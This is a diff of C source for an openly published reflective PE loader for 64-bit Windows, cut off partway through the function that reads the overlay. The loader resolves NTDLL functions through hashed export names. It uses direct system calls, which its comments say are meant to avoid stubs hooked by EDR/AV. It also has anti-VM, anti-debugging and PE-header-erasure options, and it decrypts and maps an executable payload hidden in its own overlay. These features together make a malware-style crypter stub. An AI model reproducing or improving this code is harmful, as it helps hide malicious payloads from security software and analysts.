@@ -1,103 +1,130 @@
 /*====================================*/
 // [ OWNER ]
 //     CREATOR  : Vladislav Khudash
-//     AGE      : 17
+//     AGE      : 18
 //     LOCATION : Ukraine
 //
 // [ PINFO ]
-//     DATE     : 01.08.2026
-//     PROJECT  : REFLECTIVE-PE-LOADER
+//     DATE     : 19.12.2026
+//     PROJECT  : Reflective PE-Loader
 //     PLATFORM : WIN64
 /*====================================*/
 
 
 
 
-/* GitHub: https://github.com/vk-candpython/peldr
+/*
+GitHub: https://github.com/vk-candpython/peldr
+
+REQUIREMENTS:
+    Compiler : MinGW-w64 (GCC)
+    Support  : x86_64 Windows (PE32+)
+
+NOTE:
+    Read this codebase on its own terms — every unconventional pattern,
+    abstraction, and low-level operation is intentional by design.
+*/
 
 
-REQUIREMENTS (
-    Сompiler : MinGW-w64 (w64devkit: https://github.com/skeeto/w64devkit/releases)
-    Support  : Windows x64 (PE32+)
-)
 
 
-https://github.com/vk-candpython/peldr/blob/main/loader.h
-
-INTERNAL LOADER DECLARATIONS */
+// https://github.com/vk-candpython/peldr/blob/main/loader.h
 #include "loader.h"
-
-
 
 
 /* Compile-time validation of feature flags */
 
-#define _FLAG_IS_BOOLEAN(flg) _Static_assert(                     \
-    ((flg) == FALSE) || ((flg) == TRUE),                          \
-    "Build flag: '" #flg "', must be either (FALSE) or (TRUE)"    \
+#define FLAG_IS_BOOLEAN_(flg) ASSERT_(                                \
+    ((flg) == FALSE) || ((flg) == TRUE),                              \
+    "Build flag: "#flg" must be set to either FALSE (0) or TRUE (1)." \
 )
 
 
-_FLAG_IS_BOOLEAN(  USING_ANTI_VM           );
-_FLAG_IS_BOOLEAN(  USING_ANTI_DEBUG        );
-_FLAG_IS_BOOLEAN(  USING_ERASE_PE_HEADERS  );
+FLAG_IS_BOOLEAN_(  USING_DIRECT_SYSCALL    );
+FLAG_IS_BOOLEAN_(  USING_ANTI_VM           );
+FLAG_IS_BOOLEAN_(  USING_ANTI_DEBUG        );
+FLAG_IS_BOOLEAN_(  USING_ERASE_PE_HEADERS  );
 
 
-#undef _FLAG_IS_BOOLEAN
+#undef FLAG_IS_BOOLEAN_
 
 
 
 
 /* Function pointers resolved from NTDLL exports */
 
-static  NtTerminateProcess_t         pNtTerminateProcess = NULL  ; // Safe _exit if unresolved
-static  NtClose_t                    pNtClose                    ;
+static  NtTerminateProcess_t         G_pNtTerminateProcess = NULL  ; // Safe _exit if unresolved
+static  NtClose_t                    G_pNtClose                    ;
 
-static  NtAllocateVirtualMemory_t    pNtAllocateVirtualMemory    ;
-static  NtProtectVirtualMemory_t     pNtProtectVirtualMemory     ;
-static  NtFreeVirtualMemory_t        pNtFreeVirtualMemory        ;
+static  NtAllocateVirtualMemory_t    G_pNtAllocateVirtualMemory    ;
+static  NtProtectVirtualMemory_t     G_pNtProtectVirtualMemory     ;
+static  NtFreeVirtualMemory_t        G_pNtFreeVirtualMemory        ;
 
 #if (USING_ANTI_VM)
-static  NtOpenKey_t                  pNtOpenKey                  ;
-static  NtEnumerateKey_t             pNtEnumerateKey             ;
-#endif
+static  NtOpenKey_t                  G_pNtOpenKey                  ;
+static  NtEnumerateKey_t             G_pNtEnumerateKey             ;
+#endif /* USING_ANTI_VM */
 
-static  NtOpenFile_t                 pNtOpenFile                 ;
-static  NtReadFile_t                 pNtReadFile                 ;
-static  NtQueryInformationFile_t     pNtQueryInformationFile     ;
+static  NtOpenFile_t                 G_pNtOpenFile                 ;
+static  NtReadFile_t                 G_pNtReadFile                 ;
+static  NtQueryInformationFile_t     G_pNtQueryInformationFile     ;
 
-static  NtQueryInformationProcess_t  pNtQueryInformationProcess  ;
+static  NtQueryInformationProcess_t  G_pNtQueryInformationProcess  ;
 
-static  LdrLoadDll_t                 pLdrLoadDll                 ;
-static  LdrGetProcedureAddress_t     pLdrGetProcedureAddress     ;
-static  RtlAddFunctionTable_t        pRtlAddFunctionTable        ;
+static  LdrLoadDll_t                 G_pLdrLoadDll                 ;
+static  LdrGetProcedureAddress_t     G_pLdrGetProcedureAddress     ;
+static  RtlAddFunctionTable_t        G_pRtlAddFunctionTable        ;
+
+/* End of NTDLL function pointers */
 
 
 
 
-/* Terminate current process with status code,
-   Uses only in LOADER-ENTRY-POINT
-   (_NtStatusExit & _exit) */
-#define NT_EXIT(status) do {               \
-    _NtStatusExit = (NTSTATUS)(status);    \
-    goto _exit;                            \
+#if (USING_DIRECT_SYSCALL)
+/* System Service Numbers (SSN) from NTDLL stubs */
+
+static  DWORD  g_ssnNtTerminateProcess         ;
+static  DWORD  g_ssnNtClose                    ;
+
+static  DWORD  g_ssnNtAllocateVirtualMemory    ;
+static  DWORD  g_ssnNtProtectVirtualMemory     ;
+static  DWORD  g_ssnNtFreeVirtualMemory        ;
+
+#if (USING_ANTI_VM)
+static  DWORD  g_ssnNtOpenKey                  ;
+static  DWORD  g_ssnNtEnumerateKey             ;
+#endif /* USING_ANTI_VM */
+
+static  DWORD  g_ssnNtOpenFile                 ;
+static  DWORD  g_ssnNtReadFile                 ;
+static  DWORD  g_ssnNtQueryInformationFile     ;
+
+static  DWORD  g_ssnNtQueryInformationProcess  ;
+
+/* End of SSN */
+
+
+/* Extract SSN from canonical Nt* stub prolog */
+DEC_FUNC(DWORD) ExtractNtSSN(CONST_PTR(BYTE) pFunc) {
+    const UINT32 prolog = *(PUINT32)pFunc;
+
+    /* Hooked stub (EDR/AV) or unsupported NTDLL build */
+    IF_UNLIKE (prolog != NTDLL_SYSCALL_STUB_PROLOG)
+        return SSN_INVALID;
+
+    /* SSN follows the B8 opcode */
+    return *(PDWORD)(pFunc + sizeof(prolog));
+}
+
+#define NT_INIT_SSN(name) do {                    \
+    g_ssn##name = ExtractNtSSN((PBYTE)G_p##name); \
+                                                  \
+    IF_UNLIKE (g_ssn##name == SSN_INVALID)        \
+        NT_EXIT(STATUS_DATA_ERROR);               \
 } while (0)
 
 
-/* Universal NT String Initializer
-   using compiler type deduction */
-#define NT_INIT_STRING(dst, src) do {                        \
-    typeof(dst) _d = (dst);                                  \
-    typeof(src) _s = (src);                                  \
-    typeof(src) _p = _s;                                     \
-                                                             \
-    WHILE_LIKE (*_p) ++_p;                                   \
-    const USHORT _ln = (USHORT)((_p - _s) * sizeof(*_s));    \
-                                                             \
-    _d->Buffer        = (typeof(_d->Buffer))_s;              \
-    _d->Length        = _ln;                                 \
-    _d->MaximumLength = _ln + sizeof(*_s);                   \
-} while (0)
+#endif /* USING_DIRECT_SYSCALL */
 
 
 
@@ -107,54 +134,47 @@ DEC_FUNC(DWORD) HashStr(PCSTR s) {
     DWORD h = HASH_STR_SEED;
     BYTE  c;
 
-
-    WHILE_LIKE (c = (BYTE)*s++) {
+    WHILE_LIKE (c = (BYTE)(*s++)) {
         /* ASCII case-folding */
-        c |= ASCII_FOLD_MASK(c);
+        c |= CHAR_CASEFOLD_MASK8(c); // mask => 0x00 or 0x20
 
         /* DJB15 iterative hash step */
         h = ((h << 4) - h) + c;
     }
 
-
     return h;
 }
-
-
 
 
 /* Get NTDLL base address from PEB module list */
 DEC_FUNC(HMODULE) GetNtdllAddr(CONST_PTR(MN_PEB) peb) {
     CONST_PTR(LIST_ENTRY) mdl = &peb->Ldr->InMemoryOrderModuleList;
 
-
     FOR_LIKE (const LIST_ENTRY *e = mdl->Flink,  e != mdl,  e = e->Flink) {
         CONST_PTR(MN_LDR_DATA_TABLE_ENTRY) rc =
             CONTAINING_RECORD(e, MN_LDR_DATA_TABLE_ENTRY, InMemoryOrderLinks);
 
-        IF_UNLIKE (rc->BaseDllName.Length == NTDLL_NAME_SZ) {
-            /* Read first 8 bytes of DLL name as hash/integer */
-            const UINT64 nm = *(DEC_UNALIGNED(UINT64)*)rc->BaseDllName.Buffer;
+        CONST_PTR(UNICODE_STRING) pDlNm = &rc->BaseDllName;
 
-            IF_LIKE ((nm | ASCII_CASE_MASK) == NTDLL_NAME_HASH)
+        IF_UNLIKE (pDlNm->Length == NTDLL_NAME_SZ) {
+            /* Read first 8 bytes of DLL name as hash/integer */
+            const UINT64 NmHs = *(PUINT64)pDlNm->Buffer;
+
+            IF_LIKE ((NmHs | ASCII_LOWCASE_MASK64) == NTDLL_NAME_HASH)
                 return (HMODULE)rc->DllBase;
         }
     }
-
 
     return NULL;
 }
 
 
-
-
 /* Resolve NTDLL exports
    and initialize function table */
 DEC_FUNC(BOOLEAN) InitNtdllFunctions(
-    HMODULE                         hmd,
-    CONST_PTR(IMAGE_DATA_DIRECTORY) exdr,
-    RESTR_PTR(NT_PFUNC_ENTRY) const ent,
-    const BYTE                      eSz
+    HMODULE                               hmd,
+    CONST_PTR(IMAGE_DATA_DIRECTORY)       exdr,
+    RESTR_PTR(const NT_PFUNC_TABLE) const tab
 ) {
     const DWORD exBeg = exdr->VirtualAddress,
                 exEnd = exBeg + exdr->Size;
@@ -169,42 +189,36 @@ DEC_FUNC(BOOLEAN) InitNtdllFunctions(
 
 
     CONST_PTR(DWORD) addrEnd = addr + extb->NumberOfNames;
-    BYTE             left    = eSz;
+    BYTE             left    = tab->Size;
 
     FOR_LIKE (,  left && (addr < addrEnd),  (addr++, ordd++)) {
         const DWORD hs = HashStr(RVA(PCSTR, hmd, *addr));
 
-        FOR_LIKE (BYTE j = 0,  j < eSz,  j++) {
-            IF_UNLIKE (ent[j].Hash == hs) {
+        FOR_LIKE (BYTE j = 0,  j < tab->Size,  j++) {
+            IF_UNLIKE (tab->Hash[j] == hs) {
                 const DWORD frv = func[*ordd];
 
                 /* Forwarded exports are not supported */
                 IF_UNLIKE ((frv >= exBeg) && (frv < exEnd))
                     return FALSE;
 
-
                 /* Store resolved function address */
-                *ent[j].Func = RVA(PVOID, hmd, frv);
-
+                *tab->Func[j] = RVA(PVOID, hmd, frv);
                 --left;
                 break;
             }
         }
     }
 
-
     /* TRUE if all functions resolved */
     return !left;
 }
-
-
 
 
 /* Initialize required NTDLL exports from the PEB */
 DEC_FUNC(BOOLEAN) InitNtdllApi(CONST_PTR(MN_PEB) peb) {
     const HMODULE h = GetNtdllAddr(peb);
     IF_UNLIKE (!h) return FALSE;
-
 
     CONST_PTR(IMAGE_NT_HEADERS64) hdNt =
         RVA(PIMAGE_NT_HEADERS64, h, DOS_LFANEW(h));
@@ -213,35 +227,83 @@ DEC_FUNC(BOOLEAN) InitNtdllApi(CONST_PTR(MN_PEB) peb) {
         &hdNt->OptionalHeader.DataDirectory[IMAGE_DIRECTORY_ENTRY_EXPORT];
 
 
-    NT_PFUNC_ENTRY ent[] = {
-{ HASH_NtTerminateProcess        , (PVOID*)&pNtTerminateProcess        },
-{ HASH_NtClose                   , (PVOID*)&pNtClose                   },
+    const DWORD HashNtFuncs[] = {
+        HASH_NtTerminateProcess,
+        HASH_NtClose,
 
-{ HASH_NtAllocateVirtualMemory   , (PVOID*)&pNtAllocateVirtualMemory   },
-{ HASH_NtProtectVirtualMemory    , (PVOID*)&pNtProtectVirtualMemory    },
-{ HASH_NtFreeVirtualMemory       , (PVOID*)&pNtFreeVirtualMemory       },
+        HASH_NtAllocateVirtualMemory,
+        HASH_NtProtectVirtualMemory,
+        HASH_NtFreeVirtualMemory,
 
-#if (USING_ANTI_VM)
-{ HASH_NtOpenKey                 , (PVOID*)&pNtOpenKey                 },
-{ HASH_NtEnumerateKey            , (PVOID*)&pNtEnumerateKey            },
-#endif
+    #if (USING_ANTI_VM)
+        HASH_NtOpenKey,
+        HASH_NtEnumerateKey,
+    #endif /* USING_ANTI_VM */
 
-{ HASH_NtOpenFile                , (PVOID*)&pNtOpenFile                },
-{ HASH_NtReadFile                , (PVOID*)&pNtReadFile                },
-{ HASH_NtQueryInformationFile    , (PVOID*)&pNtQueryInformationFile    },
+        HASH_NtOpenFile,
+        HASH_NtReadFile,
+        HASH_NtQueryInformationFile,
 
-{ HASH_NtQueryInformationProcess , (PVOID*)&pNtQueryInformationProcess },
+        HASH_NtQueryInformationProcess,
 
-{ HASH_LdrLoadDll                , (PVOID*)&pLdrLoadDll                },
-{ HASH_LdrGetProcedureAddress    , (PVOID*)&pLdrGetProcedureAddress    },
-{ HASH_RtlAddFunctionTable       , (PVOID*)&pRtlAddFunctionTable       },
+        HASH_LdrLoadDll,
+        HASH_LdrGetProcedureAddress,
+        HASH_RtlAddFunctionTable
+    };
+
+    PVOID *const PtrNtFuncs[] = {
+        (PVOID*)&G_pNtTerminateProcess,
+        (PVOID*)&G_pNtClose,
+
+        (PVOID*)&G_pNtAllocateVirtualMemory,
+        (PVOID*)&G_pNtProtectVirtualMemory,
+        (PVOID*)&G_pNtFreeVirtualMemory,
+
+    #if (USING_ANTI_VM)
+        (PVOID*)&G_pNtOpenKey,
+        (PVOID*)&G_pNtEnumerateKey,
+    #endif /* USING_ANTI_VM */
+
+        (PVOID*)&G_pNtOpenFile,
+        (PVOID*)&G_pNtReadFile,
+        (PVOID*)&G_pNtQueryInformationFile,
+
+        (PVOID*)&G_pNtQueryInformationProcess,
+
+        (PVOID*)&G_pLdrLoadDll,
+        (PVOID*)&G_pLdrGetProcedureAddress,
+        (PVOID*)&G_pRtlAddFunctionTable
     };
 
 
-    return InitNtdllFunctions(h, exdr, ent, sizeof(ent) / sizeof(*ent));
+    const NT_PFUNC_TABLE TabNtFuncs = {
+        .Size = sizeof(HashNtFuncs) / sizeof(*HashNtFuncs),
+        .Hash = HashNtFuncs,
+        .Func = PtrNtFuncs
+    };
+
+    return InitNtdllFunctions(h, exdr, &TabNtFuncs);
 }
 
 
+
+
+/* Universal NT String Initializer
+   using compiler type deduction */
+#define NT_INIT_STRING(dst, src) do {                          \
+    typeof((dst)) siDst__ = (dst);                             \
+    typeof((src)) siSrc__ = (src);                             \
+                                                               \
+    typeof(siSrc__) siPtr__ = siSrc__;                         \
+    WHILE_LIKE (*siPtr__) ++siPtr__;                           \
+                                                               \
+    const USHORT siLen__ = (USHORT)(                           \
+        (siPtr__ - siSrc__) * sizeof(*siSrc__));               \
+                                                               \
+    siDst__->Buffer        = (typeof(siDst__->Buffer))siSrc__; \
+    siDst__->Length        = siLen__;                          \
+    siDst__->MaximumLength = siLen__ + sizeof(*siSrc__);       \
+} while (0)
 
 
 /* Load a DLL via LdrLoadDll */
@@ -251,7 +313,7 @@ DEC_FUNC(HMODULE) LoadDll(PCWSTR nm) {
 
     NT_INIT_STRING(&s, nm);
 
-    pLdrLoadDll(NULL, NULL, &s, &h);
+    G_pLdrLoadDll(NULL, NULL, &s, &h);
     return (HMODULE)h;
 }
 
@@ -262,18 +324,17 @@ DEC_FUNC(FARPROC) GetProcedureAddr(
     PCSTR         nm,
     const ULONG   ord
 ) {
-    PVOID p = NULL;
+    PVOID        pFun = NULL;
+    PANSI_STRING pNam = NULL;
+    ANSI_STRING  s;
 
     IF_LIKE (nm) {
-        ANSI_STRING s;
         NT_INIT_STRING(&s, nm);
-        pLdrGetProcedureAddress(hmd, &s, 0, &p);
-    }
-    else {
-        pLdrGetProcedureAddress(hmd, NULL, ord, &p);
+        pNam = &s;
     }
 
-    return (FARPROC)p;
+    G_pLdrGetProcedureAddress(hmd, pNam, ord, &pFun);
+    return (FARPROC)pFun;
 }
 
 
@@ -286,7 +347,7 @@ DEC_FUNC(VOID) CopyImageData(
     CONST_PTR(IMAGE_NT_HEADERS64) hdNt
 ) {
     /* Copy PE headers */
-    MEMCPY(img, buf, hdNt->OptionalHeader.SizeOfHeaders);
+    REP_MOVSB(img, buf, hdNt->OptionalHeader.SizeOfHeaders);
 
 
     const IMAGE_SECTION_HEADER *sn =
@@ -300,25 +361,23 @@ DEC_FUNC(VOID) CopyImageData(
         const DWORD vrSz = sn->Misc.VirtualSize,
                     rwSz = sn->SizeOfRawData;
 
-        /* Skip virtual-only sections
-           with no data */
+        /* Skip virtual-only sections with no data */
         IF_UNLIKE (!vrSz) continue;
 
 
         const PVOID     dst = RVA(PVOID, img, sn->VirtualAddress  );
         CONST_PTR(VOID) src = RVA(PVOID, buf, sn->PointerToRawData);
-        const DWORD     sz  = min(vrSz, rwSz);
+        const DWORD     sz  = MIN(vrSz, rwSz);
 
 
         /* Copy section data to image */
-        IF_LIKE (sz) MEMCPY(dst, src, sz);
+        IF_LIKE (sz) REP_MOVSB(dst, src, sz);
 
         /* Zero out the rest of the section */
-        IF_UNLIKE (vrSz > rwSz) ZEROS((PBYTE)dst + rwSz, vrSz - rwSz);
+        IF_UNLIKE (vrSz > rwSz) REP_STOSB_ZEROS(
+            (PBYTE)dst + rwSz, vrSz - rwSz);
     }
 }
-
-
 
 
 /* Apply base relocations to the mapped image */
@@ -344,31 +403,26 @@ DEC_FUNC(VOID) ApplyImageRelocations(
     CONST_PTR(IMAGE_BASE_RELOCATION) rlEnd =
         RVA(PIMAGE_BASE_RELOCATION, rl, ldr->Size);
 
-
     /* Process each relocation block */
     WHILE_LIKE (rl < rlEnd) {
-        const PBYTE     blkVA = RVA(PBYTE, img, rl->VirtualAddress);
         const WORD     *it    = (PWORD)(rl + 1);
         CONST_PTR(WORD) itEnd = it + RELOC_ENTRY_COUNT(rl);
-
+        const PBYTE     blkVA = RVA(PBYTE, img, rl->VirtualAddress);
 
         /* Apply all fixups in this block */
         FOR_LIKE (,  it < itEnd,  it++) {
-            const WORD entry = *it;
+            const WORD ent = *it;
 
-            IF_LIKE (RELOC_IS_DIR64(entry)) {
-                const DWORD ofs = RELOC_BLOCK_OFFSET(entry);
+            IF_LIKE (RELOC_IS_DIR64(ent)) {
+                const DWORD ofs = RELOC_BLOCK_OFFSET(ent);
                 *(PULONGLONG)(blkVA + ofs) += dlt;
             }
         }
-
 
         /* Advance to next relocation block */
         rl = RVA(PIMAGE_BASE_RELOCATION, rl, rl->SizeOfBlock);
     }
 }
-
-
 
 
 /* Resolve imports for the mapped image */
@@ -382,7 +436,6 @@ DEC_FUNC(BOOLEAN) ProcessImageImports(
     /* No imports to process */
     IF_UNLIKE (!imdr->VirtualAddress) return TRUE;
 
-
     const IMAGE_IMPORT_DESCRIPTOR *ids =
         RVA(PIMAGE_IMPORT_DESCRIPTOR, img, imdr->VirtualAddress);
 
@@ -390,49 +443,40 @@ DEC_FUNC(BOOLEAN) ProcessImageImports(
     WCHAR DEC_ALIGN_BUF libName[MAX_NAME_LEN];
 
     WHILE_LIKE (ids->Name) {
-    {//* INITIALIZE LIBRARY NAME (convert CHAR to WCHAR)
-        const CHAR *_s = RVA(PCHAR, img, ids->Name);
-        PWCHAR      _p = libName;
-
-        WHILE_LIKE (*_s) *_p++ = (WCHAR)*_s++;
-        *_p = L'\0';
-    }//* INITIALIZE LIBRARY NAME
-
+        CONVERT_BYTE_TO_WCHAR(libName, RVA(PBYTE, img, ids->Name));
 
         const HMODULE hLib = LoadDll((PCWSTR)libName);
         IF_UNLIKE (!hLib) return FALSE;
 
-        const DWORD lAtr = ids->Characteristics;
+        const DWORD lAtr = ids->OriginalFirstThunk;
 
 
-        IMAGE_THUNK_DATA
-            *tnk = RVA(PIMAGE_THUNK_DATA, img, ids->FirstThunk),
-            *otk = lAtr? RVA(PIMAGE_THUNK_DATA, img, lAtr) : tnk;
-
+        IMAGE_THUNK_DATA64
+            *tnk = RVA(PIMAGE_THUNK_DATA64, img, ids->FirstThunk),
+            *otk = lAtr? RVA(PIMAGE_THUNK_DATA64, img, lAtr) : tnk;
 
         /* Resolve each import thunk pair */
         WHILE_LIKE (tnk->u1.AddressOfData && otk->u1.AddressOfData)
     {//* while AddressOfData
-        FARPROC fAdr = NULL;
-
+        PCSTR fNam = NULL;
+        ULONG fOrd = 0;
 
         /* Resolve by ordinal */
         IF_UNLIKE (otk->u1.Ordinal & IMAGE_ORDINAL_FLAG64) {
-            const ULONG fOrd = (ULONG)((UINT16)otk->u1.Ordinal);
-
-            fAdr = GetProcedureAddr(hLib, NULL, fOrd);
+            fOrd = (ULONG)((UINT16)otk->u1.Ordinal);
         }
         /* Resolve by name */
         else {
-            CONST_PTR(IMAGE_IMPORT_BY_NAME) fNm =
+            CONST_PTR(IMAGE_IMPORT_BY_NAME) imNm =
                 RVA(PIMAGE_IMPORT_BY_NAME, img, otk->u1.AddressOfData);
 
-            fAdr = GetProcedureAddr(hLib, (PCSTR)fNm->Name, 0);
+            fNam = (PCSTR)imNm->Name;
         }
 
-
         /* Commit resolved address to IAT */
+        const FARPROC fAdr = GetProcedureAddr(hLib, fNam, fOrd);
         IF_UNLIKE (!fAdr) return FALSE;
+
         tnk->u1.Function = (ULONGLONG)fAdr;
 
 
@@ -441,11 +485,8 @@ DEC_FUNC(BOOLEAN) ProcessImageImports(
         ++ids;
     }
 
-
     return TRUE;
 }
-
-
 
 
 /* Register exception handlers for the mapped image */
@@ -456,18 +497,15 @@ DEC_FUNC(BOOLEAN) InitImageExceptionTable(
     CONST_PTR(IMAGE_DATA_DIRECTORY) ldr =
         &hdOpt->DataDirectory[IMAGE_DIRECTORY_ENTRY_EXCEPTION];
 
+    /* No exception directory to register */
+    IF_UNLIKE (!ldr->VirtualAddress) return TRUE;
 
-    IF_LIKE (ldr->VirtualAddress)
-        return pRtlAddFunctionTable(
-            RVA(PRUNTIME_FUNCTION, img, ldr->VirtualAddress),
-            (ULONG)(ldr->Size / sizeof(RUNTIME_FUNCTION)),
-            (ULONG64)img
-        );
-
-    return TRUE;
+    return G_pRtlAddFunctionTable(
+        RVA(PRUNTIME_FUNCTION, img, ldr->VirtualAddress),
+        (ULONG)(ldr->Size / sizeof(RUNTIME_FUNCTION)),
+        (ULONG64)img
+    );
 }
-
-
 
 
 /* Initialize security cookie from load config */
@@ -486,12 +524,10 @@ DEC_FUNC(VOID) InitImageSecurityCookie(
         RVA(PIMAGE_LOAD_CONFIG_DIRECTORY64, img, lcd->VirtualAddress);
 
     IF_LIKE (lc->SecurityCookie) {
-        PULONGLONG ckAdr = (PULONGLONG)lc->SecurityCookie;
-        *ckAdr = (ULONGLONG)img ^ *(volatile const ULONGLONG*)KUSER_INTERRUPT_TIME;
+        const PULONGLONG ckAdr = (PULONGLONG)lc->SecurityCookie;
+        *ckAdr = (ULONGLONG)img ^ *(volatile ULONGLONG*)VA_KUSER_INTERRUPT_TIME;
     }
 }
-
-
 
 
 /* Set memory protection for image sections */
@@ -500,24 +536,14 @@ DEC_FUNC(BOOLEAN) SetImageSectionsPermission(
     CONST_PTR(IMAGE_NT_HEADERS64) hdNt
 ) {
 {//* Protect PE headers as read-only
-    ULONG  hdOlp;
     PVOID  hdAdr = img;
     SIZE_T hdSz  = (SIZE_T)hdNt->OptionalHeader.SizeOfHeaders;
+    ULONG  hdOlp;
 
-    IF_NTFAIL (pNtProtectVirtualMemory(NT_CUR_PROCESS,
+    IF_NTFAIL (G_pNtProtectVirtualMemory(NT_CUR_PROCESS,
         &hdAdr, &hdSz, PAGE_READONLY, &hdOlp)
     ) return FALSE;
 }//* PE headers
-
-
-
-    /* Section permission lookup table */
-    const ULONG ProtTab[] = {
-        PAGE_NOACCESS,     PAGE_EXECUTE,
-        PAGE_READONLY,     PAGE_EXECUTE_READ,
-        PAGE_READWRITE,    PAGE_EXECUTE_READWRITE,
-        PAGE_READWRITE,    PAGE_EXECUTE_READWRITE
-    };
 
 
     const IMAGE_SECTION_HEADER *scCur =
@@ -526,27 +552,34 @@ DEC_FUNC(BOOLEAN) SetImageSectionsPermission(
     CONST_PTR(IMAGE_SECTION_HEADER) scEnd =
         scCur + hdNt->FileHeader.NumberOfSections;
 
-
     /* Apply protection to each section */
     FOR_LIKE (,  scCur < scEnd,  scCur++) {
-        ULONG  olp;
         SIZE_T vsz = (SIZE_T)scCur->Misc.VirtualSize;
         PVOID  adr = RVA(PVOID, img, scCur->VirtualAddress);
+        ULONG  prot, olp;
 
-        const BYTE idx = SECTION_PROT_IDX(scCur->Characteristics);
+        const BYTE idx = (BYTE)SEC_PROT_IDX(scCur->Characteristics);
 
-        IF_NTFAIL (pNtProtectVirtualMemory(NT_CUR_PROCESS,
-            &adr, &vsz, ProtTab[idx], &olp)
+        switch (idx) {
+            case SEC_PROT_NONE : prot = PAGE_NOACCESS          ; break;
+            case SEC_PROT_X    : prot = PAGE_EXECUTE           ; break;
+            case SEC_PROT_R    : prot = PAGE_READONLY          ; break;
+            case SEC_PROT_RX   : prot = PAGE_EXECUTE_READ      ; break;
+            case SEC_PROT_RW   : prot = PAGE_READWRITE         ; break;
+            case SEC_PROT_RWX  : prot = PAGE_EXECUTE_READWRITE ; break;
+
+            default: return FALSE;
+        }
+
+        IF_NTFAIL (G_pNtProtectVirtualMemory(NT_CUR_PROCESS,
+            &adr, &vsz, prot, &olp)
         ) return FALSE;
     }
-
 
 
     /* All permissions applied */
     return TRUE;
 }
-
-
 
 
 /* Execute TLS callbacks from PE image */
@@ -559,7 +592,6 @@ DEC_FUNC(VOID) ExecuteImageTLS(
 
     /* Skip if TLS directory is missing */
     IF_UNLIKE (!tdr->VirtualAddress) return;
-
 
     CONST_PTR(IMAGE_TLS_DIRECTORY64) tls =
         RVA(PIMAGE_TLS_DIRECTORY64, img, tdr->VirtualAddress);
@@ -578,24 +610,24 @@ DEC_FUNC(VOID) ExecuteImageTLS(
 
 
 /* Stateful byte mixing (keyed XOR + rotation + state update) */
-#define DEC_BYTE(b, idx, stt, key, msk) ({                  \
-    const UINT32 _j   =  (*(idx))++;                        \
-    const BYTE   _s   =  *(stt);                            \
-                                                            \
-    const BYTE   _k1  =  (key)[ _j       & (msk)];          \
-    const BYTE   _k2  =  (key)[(_j >> 3) & (msk)];          \
-                                                            \
-    const BYTE   _y   =  ((_k1 << 1) | (     _k2 >> 7))     \
-                      ^  ((BYTE)_j   ^ (BYTE)(_j >> 8));    \
-    const BYTE   _m   =  _y ^ (_y >> 4);                    \
-                                                            \
-    const BYTE   _v   =  ((b) ^ _m) - (_s ^ _k1);           \
-    const BYTE   _r   =  _rotr8(_v, 3);                     \
-                                                            \
-    *(stt)            =  (_r + _k2) ^ (_s >> 1);            \
-                                                            \
-    /* Return decrypt byte */                               \
-    _r;                                                     \
+#define DEC_BYTE(b, idx, stt, key, msk) ({               \
+    const UINT32 _j   =  (*(idx))++;                     \
+    const BYTE   _s   =  *(stt);                         \
+                                                         \
+    const BYTE   _k1  =  (key)[ _j       & (msk)];       \
+    const BYTE   _k2  =  (key)[(_j >> 3) & (msk)];       \
+                                                         \
+    const BYTE   _y   =  ((_k1 << 1) | (     _k2 >> 7))  \
+                      ^  ((BYTE)_j   ^ (BYTE)(_j >> 8)); \
+    const BYTE   _m   =  _y ^ (_y >> 4);                 \
+                                                         \
+    const BYTE   _v   =  ((b) ^ _m) - (_s ^ _k1);        \
+    const BYTE   _r   =  ROTR8(_v, 3);                   \
+                                                         \
+    *(stt)            =  (_r + _k2) ^ (_s >> 1);         \
+                                                         \
+    /* Return decrypt byte */                            \
+    _r;                                                  \
 })
 
 
@@ -637,9 +669,9 @@ DEC_FUNC(VOID) UnPackData(
 
 
 /* Release and nullify a virtual memory buffer */
-DEC_FUNC(VOID) FreeBuf(PVOID *pBuf) {
+DEC_FUNC(VOID) FreeNtBuf(PVOID *pBuf) {
     SIZE_T zr = 0;
-    pNtFreeVirtualMemory(NT_CUR_PROCESS, pBuf, &zr, MEM_RELEASE);
+    G_pNtFreeVirtualMemory(NT_CUR_PROCESS, pBuf, &zr, MEM_RELEASE);
 
     *pBuf = NULL;
 }
@@ -659,37 +691,36 @@ DEC_FUNC(const BYTE*) ReadOverLay(VOID) {
     PUNICODE_STRING fPath;
 
     BYTE DEC_ALIGN_BUF pthBuf[MAX_PATH_LEN + sizeof(UNICODE_STRING)];
-    ULONG pthBln;
-
+    ULONG              pthBln;
 
 
     /* Retrieve the native NT path
        of the current executable */
-    IF_NTFAIL (pNtQueryInformationProcess(
+    IF_NTFAIL (G_pNtQueryInformationProcess(
         NT_CUR_PROCESS, ProcessImageFileName,
         pthBuf, sizeof(pthBuf), &pthBln
-    )) goto _ret;
+    )) goto LB_ret;
 
     fPath = (PUNICODE_STRING)pthBuf;
 
 
-    IO_STATUS_BLOCK   io;
-    OBJECT_ATTRIBUTES attr = DEC_OBJATTR_CASE_INSENSITIVE(fPath);
-
-    IF_NTFAIL (pNtOpenFile(
-        &hFile, FILE_READ_DATA|SYNCHRONIZE,
-        &attr, &io, FILE_SHARE_READ,
-        FILE_SYNCHRONOUS_IO_NONALERT|FILE_NON_DIRECTORY_FILE
-    )) goto _ret;
-
-
+    IO_STATUS_BLOCK           io;
+    OBJECT_ATTRIBUTES         attr = DEC_OBJATTR_CASE_INSENSITIVE(fPath);
     FILE_STANDARD_INFORMATION fsi;
 
-    IF_NTFAIL (pNtQueryInformationFile(
-        hFile,
-        &io, &fsi, sizeof(fsi),
-        FileStandardInformation
-    )) goto _ret;
+    IF_UNLIKE (
+        NT_FAIL(G_pNtOpenFile(
+            &hFile, FILE_READ_DATA|SYNCHRONIZE,
+            &attr, &io, FILE_SHARE_READ,
+            FILE_SYNCHRONOUS_IO_NONALERT|FILE_NON_DIRECTORY_FILE
+        ))
+    ||
+        NT_FAIL(G_pNtQueryInformationFile(
+            hFile,
+            &io, &fsi, sizeof(fsi),
+            FileStandardInformation
+        ))
+    ) goto LB_ret;
 
     UINT32 fSz = (UINT32)fsi.EndOfFile.QuadPart;
 
@@ -700,36 +731,34 @@ DEC_FUNC(const BYTE*) ReadOverLay(VOID) {
 
     /* Read overlay data length directly
        into the length variable */
-    IF_NTFAIL (pNtReadFile(
+    IF_NTFAIL (G_pNtReadFile(
         hFile,
         NULL, NULL, NULL,
         &io,  &tlLn,
         tlLn, &offS,
         NULL
-    )) goto _ret;
+    )) goto LB_ret;
 
 
     /* Account for the size marker itself
        and verify bounds */
     tlLn += DAT_LEN_SZ;
-    IF_UNLIKE (tlLn > fSz) goto _ret;
-
